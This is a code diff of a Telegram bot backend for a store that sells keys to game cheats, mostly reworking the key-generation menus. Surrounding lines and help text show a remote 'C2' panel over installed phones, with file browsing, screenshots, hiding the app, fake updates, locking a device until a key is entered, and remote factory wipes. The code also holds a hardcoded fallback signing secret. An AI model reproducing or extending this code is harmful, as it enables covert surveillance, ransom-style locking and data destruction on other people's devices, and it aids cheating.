@@ -33,7 +33,7 @@ const PANEL_NOCTURN = 'NOCTURN';
 const VALID_PANELS = ['DEFAULT', 'PAID_V2', 'NOCTURN'];
 
 // ============================================================
-// OFFSETS SYNC - signed delivery + owner pause
+// OFFSETS SYNC
 // ============================================================
 const OFFSETS_HMAC_SECRET = process.env.OFFSETS_HMAC_SECRET || 'M1-BISKUT890';
 
@@ -508,7 +508,7 @@ app.post('/api/internal/issue-key', async (req, res) => {
 });
 
 // ============================================================
-// FREE 12H KEY API - LINK 1 (Arolinks)
+// FREE 12H KEY API - LINK 1
 // ============================================================
 app.post('/api/free-key/start', async (req, res) => {
   try {
@@ -547,7 +547,7 @@ app.post('/api/free-key/start', async (req, res) => {
 });
 
 // ============================================================
-// FREE 12H KEY API - LINK 2 (VPLink)
+// FREE 12H KEY API - LINK 2
 // ============================================================
 app.post('/api/free-key/start2', async (req, res) => {
   try {
@@ -720,7 +720,7 @@ app.post('/verify', async (req, res) => {
 });
 
 // ============================================================
-// OFFSETS API - signed delivery (key verify ke baad)
+// OFFSETS API
 // ============================================================
 app.post('/api/offsets', async (req, res) => {
   try {
@@ -965,21 +965,68 @@ function c2RunCommand(deviceId, command, timeoutMs = 30000) {
 }
 
 // ============================================================
-// INLINE MENU SYSTEM
+// INLINE MENU SYSTEM (ALL PANELS BOX BASED)
 // ============================================================
 bot.onText(/\/menu/, (msg) => {
-  if (msg.from.id !== MAIN_OWNER_ID) return;
+  if (!(msg.from.id === MAIN_OWNER_ID || false)) return;
   bot.sendMessage(msg.chat.id, `<b>NOCTURN STORE ADMIN PANEL</b>\n\nSelect an option:`, {
     parse_mode: 'HTML',
     reply_markup: {
       inline_keyboard: [
-        [{ text: 'Manage Devices', callback_data: 'menu_devices' }],
-        [{ text: 'Key System (Old)', callback_data: 'menu_keys' }],
-        [{ text: 'Offsets Control', callback_data: 'menu_offsets' }]
+        [{ text: '🔑 Generate Key (All Panels)', callback_data: 'menu_gen_panel' }],
+        [{ text: '📱 Manage Devices', callback_data: 'menu_devices' }],
+        [{ text: '🔧 Offsets Control', callback_data: 'menu_offsets' }],
+        [{ text: '📋 Key Commands', callback_data: 'menu_keys' }]
       ]
     }
   });
 });
+
+function mainMenuKeyboard() {
+  return {
+    inline_keyboard: [
+      [{ text: '🔑 Generate Key (All Panels)', callback_data: 'menu_gen_panel' }],
+      [{ text: '📱 Manage Devices', callback_data: 'menu_devices' }],
+      [{ text: '🔧 Offsets Control', callback_data: 'menu_offsets' }],
+      [{ text: '📋 Key Commands', callback_data: 'menu_keys' }]
+    ]
+  };
+}
+
+const pendingGenDevice = new Map();     // reqId -> { userId, replyChatId, durationMs, durationLabel, panel, customKey }
+const pendingBulkKey = new Map();
+const pendingCustomLimit = new Map();   // reqId -> { userId, replyChatId, durationMs, durationLabel, panel, customKey }
+const pendingCustomDuration = new Map();// userId -> { panel }
+const pendingNocturnCustom = new Map(); // kept for compatibility
+
+async function askOwnerDeviceLimit(replyChatId, reqId, durationLabel, customKey, panelLabel) {
+  const panelText = panelLabel ? `Panel: ${panelLabel} | ` : '';
+  const durationText = customKey ? `Custom: ${customKey} | ${durationLabel}` : durationLabel;
+  await bot.sendMessage(replyChatId,
+    `🔑 <b>Key Banao</b>\n\n${panelText}Validity: <b>${durationText}</b>\n\nDevice limit choose karo:`,
+    {
+      parse_mode: 'HTML',
+      reply_markup: {
+        inline_keyboard: [
+          [
+            { text: '1 Device', callback_data: `gendev:1:${reqId}` },
+            { text: '2 Devices', callback_data: `gendev:2:${reqId}` },
+            { text: '5 Devices', callback_data: `gendev:5:${reqId}` }
+          ],
+          [
+            { text: '10 Devices', callback_data: `gendev:10:${reqId}` },
+            { text: '100 Devices', callback_data: `gendev:100:${reqId}` },
+            { text: 'Unlimited', callback_data: `gendev:unlimited:${reqId}` }
+          ],
+          [
+            { text: '✏️ Custom Number', callback_data: `gencustom:${reqId}` },
+            { text: '❌ Cancel', callback_data: `gencancel:${reqId}` }
+          ]
+        ]
+      }
+    }
+  );
+}
 
 bot.on('callback_query', async (query) => {
   try {
@@ -987,33 +1034,29 @@ bot.on('callback_query', async (query) => {
     const data = query.data;
     const msgId = query.message.message_id;
 
+    // ===== MAIN MENU =====
     if (data === 'menu_main') {
       bot.editMessageText(`<b>NOCTURN STORE ADMIN PANEL</b>\n\nSelect an option:`, {
         chat_id: chatId, message_id: msgId, parse_mode: 'HTML',
-        reply_markup: { inline_keyboard: [
-          [{ text: 'Manage Devices', callback_data: 'menu_devices' }],
-          [{ text: 'Key System (Old)', callback_data: 'menu_keys' }],
-          [{ text: 'Offsets Control', callback_data: 'menu_offsets' }]
-        ] }
+        reply_markup: mainMenuKeyboard()
       });
     }
+
+    // ===== OFFSETS =====
     else if (data === 'menu_offsets') {
       if (query.from.id !== MAIN_OWNER_ID) return bot.answerCallbackQuery(query.id, { text: 'Owner only', show_alert: true });
       const paused = await isOffsetsPaused();
       const statusText = paused ? 'PAUSED' : 'ACTIVE';
-      const toggleText = paused ? 'Unpause Offsets' : 'Pause Offsets';
+      const toggleText = paused ? '▶️ Unpause Offsets' : '⏸ Pause Offsets';
       const toggleData = paused ? 'offsets_unpause' : 'offsets_pause';
       bot.editMessageText(
-        `<b>OFFSETS CONTROL</b>\n\n` +
-        `Current Status: <b>${statusText}</b>\n\n` +
-        `When paused, all clients will be denied offsets delivery.\n` +
-        `They will not be able to load ESP / Aim until you unpause.`,
+        `<b>OFFSETS CONTROL</b>\n\nCurrent Status: <b>${statusText}</b>\n\nWhen paused, all clients will be denied offsets delivery.`,
         {
           chat_id: chatId, message_id: msgId, parse_mode: 'HTML',
           reply_markup: { inline_keyboard: [
             [{ text: toggleText, callback_data: toggleData }],
-            [{ text: 'Refresh', callback_data: 'menu_offsets' }],
-            [{ text: 'Back', callback_data: 'menu_main' }]
+            [{ text: '🔄 Refresh', callback_data: 'menu_offsets' }],
+            [{ text: '⬅️ Back', callback_data: 'menu_main' }]
           ] }
         }
       );
@@ -1023,16 +1066,13 @@ bot.on('callback_query', async (query) => {
       await setOffsetsPaused(true);
       await bot.answerCallbackQuery(query.id, { text: 'Offsets paused!', show_alert: true });
       await bot.editMessageText(
-        `<b>OFFSETS CONTROL</b>\n\n` +
-        `Current Status: <b>PAUSED</b>\n\n` +
-        `All clients are now denied offsets delivery.\n` +
-        `Press Unpause to restore.`,
+        `<b>OFFSETS CONTROL</b>\n\nCurrent Status: <b>PAUSED</b>\n\nAll clients are now denied offsets delivery.`,
         {
           chat_id: chatId, message_id: msgId, parse_mode: 'HTML',
           reply_markup: { inline_keyboard: [
-            [{ text: 'Unpause Offsets', callback_data: 'offsets_unpause' }],
-            [{ text: 'Refresh', callback_data: 'menu_offsets' }],
-            [{ text: 'Back', callback_data: 'menu_main' }]
+            [{ text: '▶️ Unpause Offsets', callback_data: 'offsets_unpause' }],
+            [{ text: '🔄 Refresh', callback_data: 'menu_offsets' }],
+            [{ text: '⬅️ Back', callback_data: 'menu_main' }]
           ] }
         }
       );
@@ -1042,19 +1082,202 @@ bot.on('callback_query', async (query) => {
       await setOffsetsPaused(false);
       await bot.answerCallbackQuery(query.id, { text: 'Offsets unpaused!', show_alert: true });
       await bot.editMessageText(
-        `<b>OFFSETS CONTROL</b>\n\n` +
-        `Current Status: <b>ACTIVE</b>\n\n` +
-        `Offsets delivery is active. Clients can load ESP / Aim.`,
+        `<b>OFFSETS CONTROL</b>\n\nCurrent Status: <b>ACTIVE</b>\n\nOffsets delivery is active. Clients can load ESP / Aim.`,
         {
           chat_id: chatId, message_id: msgId, parse_mode: 'HTML',
           reply_markup: { inline_keyboard: [
-            [{ text: 'Pause Offsets', callback_data: 'offsets_pause' }],
-            [{ text: 'Refresh', callback_data: 'menu_offsets' }],
-            [{ text: 'Back', callback_data: 'menu_main' }]
+            [{ text: '⏸ Pause Offsets', callback_data: 'offsets_pause' }],
+            [{ text: '🔄 Refresh', callback_data: 'menu_offsets' }],
+            [{ text: '⬅️ Back', callback_data: 'menu_main' }]
           ] }
         }
       );
     }
+
+    // ===== GENERATE KEY - PANEL SELECT =====
+    else if (data === 'menu_gen_panel') {
+      const uid = query.from.id;
+      const isOwner = (uid === MAIN_OWNER_ID);
+      if (!isOwner && !(await isAdmin(uid))) {
+        return bot.answerCallbackQuery(query.id, { text: 'Unauthorized', show_alert: true });
+      }
+
+      // Panel buttons based on access
+      let panels = [];
+      if (isOwner) {
+        panels = ['DEFAULT', 'PAID_V2', 'NOCTURN'];
+      } else {
+        const adminData = await AdminModel.findOne({ userId: uid });
+        for (const p of ['DEFAULT', 'PAID_V2', 'NOCTURN']) {
+          if (adminHasPanel(adminData, p)) panels.push(p);
+        }
+        if (panels.length === 0) {
+          return bot.answerCallbackQuery(query.id, { text: 'No panel access', show_alert: true });
+        }
+      }
+
+      const panelButtons = panels.map(p => [{
+        text: p === 'DEFAULT' ? '🆓 Free (DEFAULT)' : (p === 'PAID_V2' ? '💎 Paid (PAID_V2)' : '🌙 Nocturn (NOCTURN)'),
+        callback_data: `genpanel:${p}`
+      }]);
+      panelButtons.push([{ text: '⬅️ Back', callback_data: 'menu_main' }]);
+
+      bot.editMessageText(
+        `<b>🔑 GENERATE KEY</b>\n\n` +
+        `Panel select karo:`,
+        {
+          chat_id: chatId, message_id: msgId, parse_mode: 'HTML',
+          reply_markup: { inline_keyboard: panelButtons }
+        }
+      );
+    }
+
+    // ===== GENERATE KEY - DURATION SELECT =====
+    else if (data.startsWith('genpanel:')) {
+      const selectedPanel = data.slice('genpanel:'.length).toUpperCase();
+      if (!VALID_PANELS.includes(selectedPanel)) {
+        return bot.answerCallbackQuery(query.id, { text: 'Invalid panel', show_alert: true });
+      }
+
+      const uid = query.from.id;
+      const isOwner = (uid === MAIN_OWNER_ID);
+      if (!isOwner) {
+        const adminData = await AdminModel.findOne({ userId: uid });
+        if (!adminHasPanel(adminData, selectedPanel)) {
+          return bot.answerCallbackQuery(query.id, { text: `No ${selectedPanel} access`, show_alert: true });
+        }
+      }
+
+      const panelIcon = selectedPanel === 'DEFAULT' ? '🆓 Free' : (selectedPanel === 'PAID_V2' ? '💎 Paid' : '🌙 Nocturn');
+      bot.editMessageText(
+        `<b>🔑 ${panelIcon} — ${selectedPanel}</b>\n\n` +
+        `Duration select karo:`,
+        {
+          chat_id: chatId, message_id: msgId, parse_mode: 'HTML',
+          reply_markup: { inline_keyboard: [
+            [{ text: '1 Day', callback_data: `gendur:${selectedPanel}:1d` }, { text: '3 Days', callback_data: `gendur:${selectedPanel}:3d` }],
+            [{ text: '7 Days', callback_data: `gendur:${selectedPanel}:7d` }, { text: '15 Days', callback_data: `gendur:${selectedPanel}:15d` }],
+            [{ text: '30 Days', callback_data: `gendur:${selectedPanel}:30d` }, { text: '60 Days', callback_data: `gendur:${selectedPanel}:60d` }],
+            [{ text: '✏️ Custom Duration', callback_data: `gendur:${selectedPanel}:custom` }],
+            [{ text: '⬅️ Back', callback_data: 'menu_gen_panel' }]
+          ] }
+        }
+      );
+    }
+
+    // ===== CUSTOM DURATION INPUT =====
+    else if (data.startsWith('gendur:') && data.endsWith(':custom')) {
+      const selectedPanel = data.split(':')[1].toUpperCase();
+      await bot.answerCallbackQuery(query.id, { text: 'Duration type karo' });
+      pendingCustomDuration.set(query.from.id, { panel: selectedPanel, replyChatId: chatId });
+      return bot.editMessageText(
+        `✏️ <b>${selectedPanel}</b>\n\nDuration type karo chat mein (e.g. <code>12h</code>, <code>7d</code>, <code>30</code>):`,
+        {
+          chat_id: chatId, message_id: msgId, parse_mode: 'HTML',
+          reply_markup: { inline_keyboard: [[{ text: '❌ Cancel', callback_data: `genpanel:${selectedPanel}` }]] }
+        }
+      );
+    }
+
+    // ===== DURATION CLICKED =====
+    else if (data.startsWith('gendur:')) {
+      const parts = data.split(':');
+      const selectedPanel = parts[1].toUpperCase();
+      const durVal = parts[2];
+
+      const parsed = parseDuration(durVal);
+      if (!parsed) return bot.answerCallbackQuery(query.id, { text: 'Invalid duration', show_alert: true });
+
+      const durationLabel = formatDurationLabel(parsed);
+      const durationMs = parsed.ms;
+      const uid = query.from.id;
+      const isOwner = (uid === MAIN_OWNER_ID);
+
+      // Credits check for non-owner
+      if (!isOwner) {
+        const adminData = await AdminModel.findOne({ userId: uid });
+        const reqCredits = calculateCredits(durationMs);
+        if (!adminData || adminData.credits < reqCredits) {
+          return bot.answerCallbackQuery(query.id, { text: `Need ${reqCredits} credits`, show_alert: true });
+        }
+        if (!adminHasPanel(adminData, selectedPanel)) {
+          return bot.answerCallbackQuery(query.id, { text: `No ${selectedPanel} access`, show_alert: true });
+        }
+      }
+
+      // Owner -> device limit box. Admin -> direct 1 device.
+      if (isOwner) {
+        const reqId = `${uid}_${Date.now()}_${crypto.randomBytes(2).toString('hex')}`;
+        pendingGenDevice.set(reqId, {
+          userId: uid, replyChatId: chatId,
+          durationMs, durationLabel, panel: selectedPanel, customKey: null
+        });
+        await bot.answerCallbackQuery(query.id, { text: 'Device limit choose karo' });
+        await bot.deleteMessage(chatId, msgId).catch(() => {});
+        return askOwnerDeviceLimit(chatId, reqId, durationLabel, null, selectedPanel);
+      } else {
+        await bot.answerCallbackQuery(query.id, { text: 'Generating...' });
+        await bot.deleteMessage(chatId, msgId).catch(() => {});
+        return issueSingleKeyWithCredits({
+          clickerId: uid, replyChatId: chatId,
+          durationMs, durationLabel, panel: selectedPanel, customKey: null,
+          requestedDeviceLimit: '1', query
+        });
+      }
+    }
+
+    // ===== DEVICE LIMIT CLICK (OWNER ONLY) =====
+    else if (data.startsWith('gendev:')) {
+      const parts = data.split(':');
+      const requestedDeviceLimit = parts[1] === 'unlimited' ? 'unlimited' : parts[1];
+      const reqId = parts.slice(2).join(':');
+      const pending = pendingGenDevice.get(reqId);
+      if (!pending) return bot.answerCallbackQuery(query.id, { text: 'Request expire.' });
+      if (pending.userId !== query.from.id && query.from.id !== MAIN_OWNER_ID) {
+        return bot.answerCallbackQuery(query.id, { text: 'Sirf requester ke liye.', show_alert: true });
+      }
+      if (requestedDeviceLimit === 'unlimited' && query.from.id !== MAIN_OWNER_ID) {
+        return bot.answerCallbackQuery(query.id, { text: 'Sirf Owner unlimited!', show_alert: true });
+      }
+      pendingGenDevice.delete(reqId);
+      await bot.answerCallbackQuery(query.id, { text: 'Generating...' });
+      await bot.deleteMessage(chatId, msgId).catch(() => {});
+      await issueSingleKeyWithCredits({
+        clickerId: query.from.id, replyChatId: chatId,
+        durationMs: pending.durationMs, durationLabel: pending.durationLabel,
+        panel: pending.panel, customKey: pending.customKey || null,
+        requestedDeviceLimit, query: null
+      });
+    }
+
+    // ===== CUSTOM DEVICE LIMIT =====
+    else if (data.startsWith('gencustom:')) {
+      const reqId = data.slice('gencustom:'.length);
+      const pending = pendingGenDevice.get(reqId);
+      if (!pending) return bot.answerCallbackQuery(query.id, { text: 'Request expire.' });
+      if (pending.userId !== query.from.id && query.from.id !== MAIN_OWNER_ID) {
+        return bot.answerCallbackQuery(query.id, { text: 'Sirf requester ke liye.', show_alert: true });
+      }
+      await bot.answerCallbackQuery(query.id, { text: 'Custom number type karo' });
+      pendingCustomLimit.set(reqId, {
+        userId: query.from.id, replyChatId: chatId,
+        durationMs: pending.durationMs, durationLabel: pending.durationLabel,
+        panel: pending.panel, customKey: pending.customKey || null
+      });
+      pendingGenDevice.delete(reqId);
+      return bot.sendMessage(chatId, '✏️ Device limit number type karo (1-10000):');
+    }
+
+    // ===== CANCEL =====
+    else if (data.startsWith('gencancel:')) {
+      const reqId = data.slice('gencancel:'.length);
+      pendingGenDevice.delete(reqId);
+      pendingCustomLimit.delete(reqId);
+      await bot.answerCallbackQuery(query.id, { text: 'Cancelled' });
+      return bot.editMessageText('Key generation cancelled.', { chat_id: chatId, message_id: msgId });
+    }
+
+    // ===== DEVICES =====
     else if (data === 'menu_devices') {
       let buttons = [];
       for (let [id, d] of activeDevices) {
@@ -1062,7 +1285,7 @@ bot.on('callback_query', async (query) => {
           buttons.push([{ text: `${d.brand} ${d.model} (${id.substr(0,6)})`, callback_data: `dev_${id}` }]);
         }
       }
-      buttons.push([{ text: 'Back', callback_data: 'menu_main' }]);
+      buttons.push([{ text: '⬅️ Back', callback_data: 'menu_main' }]);
       if (buttons.length === 1) return bot.editMessageText('No devices online.', { chat_id: chatId, message_id: msgId, reply_markup: { inline_keyboard: buttons } });
       bot.editMessageText('Select an online device:', { chat_id: chatId, message_id: msgId, reply_markup: { inline_keyboard: buttons } });
     }
@@ -1078,7 +1301,7 @@ bot.on('callback_query', async (query) => {
             [{ text: 'File Manager', callback_data: `cmd_ls_${deviceId}_/sdcard/` }],
             [{ text: 'Uninstall App', callback_data: `ask_uninstall_${deviceId}` }, { text: 'Hide App', callback_data: `ask_hide_${deviceId}` }],
             [{ text: 'Fake Update', callback_data: `cmd_fakeupdate:on_${deviceId}` }, { text: 'Lock Device', callback_data: `cmd_lock_${deviceId}` }],
-            [{ text: 'Back to Devices', callback_data: 'menu_devices' }]
+            [{ text: '⬅️ Back to Devices', callback_data: 'menu_devices' }]
           ]
         }
       });
@@ -1144,13 +1367,29 @@ bot.on('callback_query', async (query) => {
         bot.sendMessage(chatId, `Error: ${escapeHTML(e.message)}`);
       }
     }
+
+    // ===== KEY COMMANDS HELP =====
     else if (data === 'menu_keys') {
-       bot.editMessageText(`Key System commands:\n\n/gen, /newkey, /gennocturn, /bulk, /devices, /lock, /unlock, etc.\n(Type these directly in chat)`, {
-        chat_id: chatId, message_id: msgId,
-        reply_markup: { inline_keyboard: [[{ text: 'Back', callback_data: 'menu_main' }]] }
-      });
+       bot.editMessageText(
+         `<b>KEY COMMANDS</b>\n\n` +
+         `Keys box se generate karo:\n` +
+         `🔑 Generate Key (All Panels) → Panel → Duration\n\n` +
+         `Extra commands:\n` +
+         `/findkey <text> — search\n` +
+         `/checkkey <KEY> — details\n` +
+         `/delkey <KEY> — delete\n` +
+         `/reset <KEY> — HWID reset\n` +
+         `/mykeys — your keys\n` +
+         `/mycredits — credits\n` +
+         `/bulk — bulk generate`,
+         {
+          chat_id: chatId, message_id: msgId, parse_mode: 'HTML',
+          reply_markup: { inline_keyboard: [[{ text: '⬅️ Back', callback_data: 'menu_main' }]] }
+        }
+      );
     }
 
+    // ===== C2 CANCEL / RESET =====
     if (data.startsWith("c2cancel:")) {
       if (query.from.id !== MAIN_OWNER_ID) return bot.answerCallbackQuery(query.id, { text: 'Owner only' });
       return bot.answerCallbackQuery(query.id, { text: 'Cancelled' });
@@ -1164,54 +1403,8 @@ bot.on('callback_query', async (query) => {
         bot.sendMessage(query.from.id, `Wipe dispatched to ${deviceId}`);
       } catch (e) { bot.sendMessage(query.from.id, `${escapeHTML(e.message)}`); }
     }
-    if (data.startsWith("gendev:")) {
-      const parts = data.split(":");
-      const requestedDeviceLimit = parts[1] === 'unlimited' ? 'unlimited' : '1';
-      const reqId = parts.slice(2).join(":");
-      let pending = pendingGenDevice.get(reqId);
-      let isGen = true;
-      if (!pending) { pending = pendingNewKey.get(reqId); isGen = false; }
-      if (!pending) return bot.answerCallbackQuery(query.id, { text: "Request expire." });
-      if (pending.userId !== query.from.id && query.from.id !== MAIN_OWNER_ID) return bot.answerCallbackQuery(query.id, { text: "Sirf requester ke liye.", show_alert: true });
-      if (requestedDeviceLimit === 'unlimited' && query.from.id !== MAIN_OWNER_ID) return bot.answerCallbackQuery(query.id, { text: "Sirf Owner unlimited!", show_alert: true });
 
-      if (isGen) pendingGenDevice.delete(reqId);
-      else pendingNewKey.delete(reqId);
-
-      const { durationMs, durationLabel, customKey } = pending;
-      await issueSingleKeyWithCredits({
-        clickerId: query.from.id, replyChatId: chatId, durationMs, durationLabel,
-        panel: pending.panel, customKey: isGen ? (customKey || null) : null,
-        requestedDeviceLimit, query
-      });
-    }
-    if (data.startsWith("gencustom:")) {
-      const reqId = data.slice('gencustom:'.length);
-      let pending = pendingGenDevice.get(reqId);
-      if (!pending) pending = pendingNewKey.get(reqId);
-      if (!pending) return bot.answerCallbackQuery(query.id, { text: "Request expire." });
-      if (pending.userId !== query.from.id && query.from.id !== MAIN_OWNER_ID) return bot.answerCallbackQuery(query.id, { text: "Sirf requester ke liye.", show_alert: true });
-      await bot.answerCallbackQuery(query.id, { text: "Custom number type karo" });
-      pendingCustomLimit.set(reqId, {
-        userId: query.from.id,
-        replyChatId: chatId,
-        durationMs: pending.durationMs,
-        durationLabel: pending.durationLabel,
-        panel: pending.panel,
-        customKey: pending.customKey || null
-      });
-      pendingGenDevice.delete(reqId);
-      pendingNewKey.delete(reqId);
-      return bot.sendMessage(chatId, "Device limit number type karo (1-10000):");
-    }
-    if (data.startsWith("gencancel:")) {
-      const reqId = data.slice('gencancel:'.length);
-      pendingGenDevice.delete(reqId);
-      pendingNewKey.delete(reqId);
-      pendingCustomLimit.delete(reqId);
-      await bot.answerCallbackQuery(query.id, { text: "Cancelled" });
-      return bot.editMessageText("Key generation cancelled.", { chat_id: chatId, message_id: msgId });
-    }
+    // ===== BULK =====
     if (data.startsWith("bulkdev:")) {
       if (query.from.id !== MAIN_OWNER_ID) return bot.answerCallbackQuery(query.id, { text: "Sirf Owner.", show_alert: true });
       const parts = data.split(":");
@@ -1247,48 +1440,305 @@ bot.on('callback_query', async (query) => {
 });
 
 // ============================================================
-// LEGACY MANUAL COMMANDS
+// LEGACY HELP
 // ============================================================
 bot.onText(/\/start/, async (msg) => {
   const chatId = msg.from.id;
   if (!(await isAdmin(chatId))) return bot.sendMessage(chatId, "Access Denied!");
 
-  let helpText = "NOCTURN STORE KEY GENERATOR\n\n";
-  helpText += "GENERATE KEYS\n";
-  helpText += "- /gen - DEFAULT key (M1-...)\n";
-  helpText += "- /gen [amount][unit] - duration\n";
-  helpText += "- /gen [KEY] [amount][unit] - custom key\n";
-  helpText += "- /newkey [amount][unit] - PAID_V2 key\n";
-  helpText += "- /gennocturn [amount][unit] - NOCTURN key\n";
-  helpText += "- /mykeys, /mycredits\n\n";
-  helpText += "SEARCH / CHECK / DELETE\n";
+  let helpText = "🌙 <b>NOCTURN STORE KEY GENERATOR</b>\n\n";
+  helpText += "🔑 <b>KEY GENERATE (Box se):</b>\n";
+  helpText += "Type /menu → <b>Generate Key (All Panels)</b>\n";
+  helpText += "→ Panel select → Duration select\n";
+  helpText += "→ (Owner) Device limit select\n";
+  helpText += "→ Key copy ke liye ready!\n\n";
+  helpText += "📋 <b>EXTRA COMMANDS:</b>\n";
   helpText += "- /findkey [text]\n";
   helpText += "- /checkkey [KEY]\n";
   helpText += "- /delkey [KEY]\n";
-  helpText += "- /reset [KEY]\n\n";
+  helpText += "- /reset [KEY]\n";
+  helpText += "- /mykeys, /mycredits\n\n";
   if (chatId === MAIN_OWNER_ID) {
-    helpText += "OWNER MAINTENANCE\n";
+    helpText += "👑 <b>OWNER:</b>\n";
+    helpText += "- /menu → Offsets Control\n";
     helpText += "- /maintenance on|off|status\n";
-    helpText += "- /offsets pause|unpause|status\n";
-    helpText += "- /bulk [count] [amount][unit]\n\n";
-    helpText += "PANEL ACCESS\n";
-    helpText += "- /setpanels [ID] DEFAULT PAID_V2 NOCTURN\n";
-    helpText += "- /setpanels [ID] ALL\n";
-    helpText += "- /adminpanels [ID]\n\n";
-    helpText += "STATS & MGMT\n";
-    helpText += "- /resellerstats, /resellerkeys [ID], /allkeys, /systemstats\n";
-    helpText += "- /pausekeys, /unpausekeys\n";
-    helpText += "- /addadmin [ID] [Credits], /addcredits [ID] [Credits]\n";
-    helpText += "- /broadcast [Message]\n\n";
-    helpText += "C2 CONTROL\n";
-    helpText += "- /devices - list online\n";
-    helpText += "- /screenshot <id> - capture screen\n";
-    helpText += "- /lock <id> <key> - lock device\n";
-    helpText += "- /unlock <id> - unlock device\n";
-    helpText += "- /factoryreset <id> - WIPE DEVICE\n";
+    helpText += "- /bulk [count] [duration]\n";
+    helpText += "- /addadmin, /addcredits, /setpanels\n";
+    helpText += "- /systemstats, /allkeys, /broadcast\n";
+    helpText += "- /devices, /screenshot, /lock, /unlock\n";
   }
-  bot.sendMessage(chatId, helpText);
+  bot.sendMessage(chatId, helpText, { parse_mode: 'HTML' });
 });
+
+// ============================================================
+// LEGACY /gen (kept for backward compat, box preferred)
+// ============================================================
+bot.onText(/\/gen(?: (.+))?/, async (msg, match) => {
+  const userId = msg.from.id;
+  const replyChatId = msg.chat.id;
+  if (!(await isAdmin(userId))) return bot.sendMessage(replyChatId, "Unauthorized!");
+  const inputArg = match[1] ? match[1].trim() : "";
+  let customKey = "";
+  let parsed = null;
+  if (inputArg) {
+    const parts = inputArg.split(/\s+/);
+    if (parts.length === 2) {
+      customKey = parts[0].toUpperCase();
+      parsed = parseDuration(parts[1]);
+      if (!parsed) return bot.sendMessage(replyChatId, "Invalid duration. Examples: 5h, 7d, 30, 2w, 30m");
+    } else if (parts.length === 1) {
+      const attempt = parseDuration(parts[0]);
+      if (attempt) parsed = attempt;
+      else { customKey = parts[0].toUpperCase(); parsed = parseDuration('30'); }
+    }
+  } else parsed = parseDuration('30');
+
+  const durationLabel = formatDurationLabel(parsed);
+  const durationMs = parsed.ms;
+  const requiredCredits = calculateCredits(durationMs);
+
+  if (userId !== MAIN_OWNER_ID) {
+    try {
+      const adminData = await AdminModel.findOne({ userId });
+      if (!adminData || adminData.credits < requiredCredits) {
+        const cc = adminData ? adminData.credits : 0;
+        return bot.sendMessage(replyChatId, `Insufficient Credits!\nNeed: ${requiredCredits}\nHave: ${cc}`);
+      }
+      if (!adminHasPanel(adminData, 'DEFAULT')) {
+        return bot.sendMessage(replyChatId, `You don't have access to generate DEFAULT keys.\nContact owner.`);
+      }
+    } catch (e) { return bot.sendMessage(replyChatId, "DB error."); }
+    return issueSingleKeyWithCredits({ clickerId: userId, replyChatId, durationMs, durationLabel, panel: 'DEFAULT', customKey: customKey || null, requestedDeviceLimit: '1' });
+  }
+
+  const reqId = `${userId}_${Date.now()}_${crypto.randomBytes(2).toString('hex')}`;
+  pendingGenDevice.set(reqId, { userId, replyChatId, durationMs, durationLabel, panel: 'DEFAULT', customKey: customKey || null, requiredCredits });
+  await askOwnerDeviceLimit(replyChatId, reqId, durationLabel, customKey, 'DEFAULT');
+});
+
+bot.onText(/\/newkey(?: (.+))?/, async (msg, match) => {
+  const userId = msg.from.id;
+  const replyChatId = msg.chat.id;
+  if (!(await isAdmin(userId))) return bot.sendMessage(replyChatId, "Unauthorized!");
+  const parsed = parseDuration(match && match[1] ? match[1] : '30');
+  if (!parsed) return bot.sendMessage(replyChatId, "Invalid duration.");
+  const durationLabel = formatDurationLabel(parsed);
+  const durationMs = parsed.ms;
+  const requiredCredits = calculateCredits(durationMs);
+
+  if (userId !== MAIN_OWNER_ID) {
+    const adminData = await AdminModel.findOne({ userId });
+    if (!adminData || adminData.credits < requiredCredits) return bot.sendMessage(replyChatId, `Insufficient Credits!\nNeed: ${requiredCredits}`);
+    if (!adminHasPanel(adminData, 'PAID_V2')) {
+      return bot.sendMessage(replyChatId, `You don't have access to generate PAID_V2 keys.\nContact owner.`);
+    }
+    return issueSingleKeyWithCredits({ clickerId: userId, replyChatId, durationMs, durationLabel, panel: 'PAID_V2', customKey: null, requestedDeviceLimit: '1' });
+  }
+
+  const reqId = `${userId}_${Date.now()}_${crypto.randomBytes(2).toString('hex')}`;
+  pendingBulkKey; // noop
+  pendingGenDevice.set(reqId, { userId, replyChatId, durationMs, durationLabel, panel: 'PAID_V2', customKey: null });
+  await askOwnerDeviceLimit(replyChatId, reqId, durationLabel, null, 'PAID_V2');
+});
+
+// /gennocturn REMOVED — Nocturn key box se banti hai
+
+// ============================================================
+// CUSTOM TEXT INPUT HANDLERS
+// ============================================================
+bot.onText(/^(\d+)$/, async (msg, match) => {
+  const chatId = msg.from.id;
+  const text = match[1];
+
+  // First check custom device limit
+  let reqId = null;
+  for (const [k, v] of pendingCustomLimit) {
+    if (v.userId === chatId) { reqId = k; break; }
+  }
+  if (reqId) {
+    const pending = pendingCustomLimit.get(reqId);
+    pendingCustomLimit.delete(reqId);
+    const n = parseInt(text, 10);
+    if (!n || n < 1 || n > 10000) {
+      return bot.sendMessage(chatId, "Invalid number. 1 se 10000 ke beech likho.");
+    }
+    const { durationMs, durationLabel, panel, customKey, replyChatId } = pending;
+    return issueSingleKeyWithCredits({
+      clickerId: chatId, replyChatId, durationMs, durationLabel,
+      panel, customKey, requestedDeviceLimit: String(n), query: null
+    });
+  }
+
+  // Check custom duration
+  const durPending = pendingCustomDuration.get(chatId);
+  if (durPending) {
+    pendingCustomDuration.delete(chatId);
+    const parsed = parseDuration(text);
+    if (!parsed) return bot.sendMessage(chatId, 'Invalid duration. Example: 12h, 7d, 30');
+    const durationLabel = formatDurationLabel(parsed);
+    const durationMs = parsed.ms;
+    const panel = durPending.panel;
+    const isOwner = (chatId === MAIN_OWNER_ID);
+
+    if (!isOwner) {
+      const adminData = await AdminModel.findOne({ userId: chatId });
+      const reqCredits = calculateCredits(durationMs);
+      if (!adminData || adminData.credits < reqCredits) return bot.sendMessage(chatId, `Need ${reqCredits} credits.`);
+      if (!adminHasPanel(adminData, panel)) return bot.sendMessage(chatId, `No ${panel} access.`);
+      return issueSingleKeyWithCredits({
+        clickerId: chatId, replyChatId: chatId,
+        durationMs, durationLabel, panel, customKey: null,
+        requestedDeviceLimit: '1'
+      });
+    }
+    const reqId2 = `${chatId}_${Date.now()}_${crypto.randomBytes(2).toString('hex')}`;
+    pendingGenDevice.set(reqId2, {
+      userId: chatId, replyChatId: chatId,
+      durationMs, durationLabel, panel, customKey: null
+    });
+    return askOwnerDeviceLimit(chatId, reqId2, durationLabel, null, panel);
+  }
+});
+
+// Custom duration with unit (e.g. 12h, 7d)
